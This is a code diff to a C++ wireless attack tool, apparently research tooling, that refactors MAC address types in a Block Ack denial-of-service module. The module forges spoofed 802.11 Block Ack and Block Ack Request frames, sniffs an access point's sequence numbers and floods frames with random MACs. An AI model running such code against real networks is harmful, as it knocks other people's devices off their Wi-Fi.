@@ -15,6 +15,7 @@
 #include <thread>
 #include <unistd.h>
 
+#include "attacks/mc_mitm/wifi_util.h"
 #include "attacks/components/setup_connections.h"
 #include "net_parser/dot11_defs.h"
 #include "attacks/components/sniffer_helper.h"
@@ -44,9 +45,9 @@ using namespace Tins;
 using namespace chrono;
 using json = nlohmann::json;
 
-RadioTap get_BAR_frame(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac, const uint8_t fn, const uint16_t sn) {
+RadioTap get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
 	//for some reason is dst first
-	Dot11BlockAckRequest bar(ap_mac, sta_mac); //  STA(attacker) -> AP
+	Dot11BlockAckRequest bar(tins_mac(ap_mac), tins_mac(sta_mac)); //  STA(attacker) -> AP
 	bar.bar_control(0x0004); // Compressed BAR, TID=0 (matches paper payload \x04\x00)
 	bar.fragment_number(fn);
 	bar.start_sequence(sn);
@@ -89,8 +90,8 @@ RadioTap get_BAR_frame(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac, 
 	return rt / bar / RawPDU(payload_data);
 }
 
-RadioTap get_BA_frame(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac, const uint16_t fn, const uint16_t sn) {
-	Dot11BlockAck ba(ap_mac, sta_mac); // spoofed STA -> AP
+RadioTap get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
+	Dot11BlockAck ba(tins_mac(ap_mac), tins_mac(sta_mac)); // spoofed STA -> AP
 	ba.fragment_number(fn);  // intentionally non-zero
 	ba.start_sequence(sn);
 	ba.bar_control(0x0004); // Compressed BA, TID=0
@@ -117,7 +118,7 @@ struct BARSContext {
 
 // dst_mac=STA: sniffs AP->STA QoS frames to get AP's current TX SN (paper BAR_SC.py: wlan dst STA)
 static void bars_sniffer_thread(
-	const HWAddress<6> &dst_mac, const string &iface, BARSContext &ctx, const int timeout_sec) {
+	const MacAddr &dst_mac, const string &iface, BARSContext &ctx, const int timeout_sec) {
 	const string filter = "wlan type data subtype qos-data and wlan addr1 " + dst_mac.to_string();
 
 	components::poll_sniffer_pdu<monostate>(
@@ -158,7 +159,7 @@ RawSocket get_unblocking_socket(const string &iface) {
 	return { fd, addr };
 }
 
-void block(const HWAddress<6> &sta_mac, const HWAddress<6> &ap_mac, const string &iface, const int frame_in_batch,
+void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, const int frame_in_batch,
 	const string &attack_type, const int duration_sec, const bool is_random, const int ms_interval) {
 	assert(attack_type == "BAR" || attack_type == "BA" || attack_type == "BARS");
 
@@ -179,7 +180,7 @@ void block(const HWAddress<6> &sta_mac, const HWAddress<6> &ap_mac, const string
 	int iteration = 0;
 	const auto end_time = steady_clock::now() + seconds(duration_sec);
 	while(steady_clock::now() < end_time) {
-		const HWAddress<6> sta_hw = is_random ? hw_capabilities::rand_mac() : sta_mac;
+		const MacAddr sta_hw = is_random ? hw_capabilities::rand_mac() : sta_mac;
 		RadioTap frame;
 		if(attack_type == "BAR") {
 			frame = get_BAR_frame(ap_mac, sta_hw);
